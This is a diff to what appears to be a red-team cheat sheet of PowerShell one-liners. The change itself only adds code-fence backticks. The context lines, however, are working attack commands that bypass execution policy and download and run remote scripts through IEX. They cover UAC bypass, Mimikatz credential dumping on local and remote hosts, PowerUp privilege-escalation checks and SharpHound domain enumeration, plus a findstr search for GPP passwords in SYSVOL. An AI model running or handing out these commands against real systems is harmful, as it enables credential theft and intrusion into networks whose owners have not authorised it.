@@ -3,14 +3,17 @@
 powershell.exe -exec bypass -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/privesc/Invoke-BypassUAC.ps1');Invoke-BypassUAC -Command 'start powershell.exe'"
 `
 ### Invoke-Mimikatz: Dump credentials from memory
+`
 powershell.exe -exec bypass -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1');Invoke-Mimikatz -DumpCreds"
-
+`
 ### Import Mimikatz Module to run further commands
+`
 powershell.exe -exec Bypass -noexit -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1')"
-
+`
 ### Invoke-MassMimikatz: Use to dump creds on remote host [replace $env:computername with target server name(s)]
+`
 powershell.exe -exec Bypass -C "IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellEmpire/PowerTools/master/PewPewPew/Invoke-MassMimikatz.ps1');'$env:COMPUTERNAME'|Invoke-MassMimikatz -Verbose"
-
+`
 ### PowerUp: Privilege escalation checks
 powershell.exe -exec Bypass -C “IEX (New-Object Net.WebClient).DownloadString(‘https://raw.githubusercontent.com/PowerShellEmpire/PowerTools/master/PowerUp/PowerUp.ps1’);Invoke-AllChecks”
 
@@ -30,7 +33,7 @@ powershell.exe -exec Bypass -noexit -C "IEX (New-Object Net.WebClient).DownloadS
 powershell.exe -exec Bypass -C "IEX(New-Object Net.Webclient).DownloadString('https://raw.githubusercontent.com/BloodHoundAD/BloodHound/master/Ingestors/SharpHound.ps1');Invoke-BloodHound"
 
 ### Find GPP Passwords in SYSVOL
-findstr /S cpassword $env:logonserver\sysvol\*.xml
+findstr /S cpassword $env:logonserver\sysvol\*.xml  
 findstr /S cpassword %logonserver%\sysvol\*.xml (cmd.exe)
 
 ### Run Powershell prompt as a different user, without loading profile to the machine [replace DOMAIN and USER]
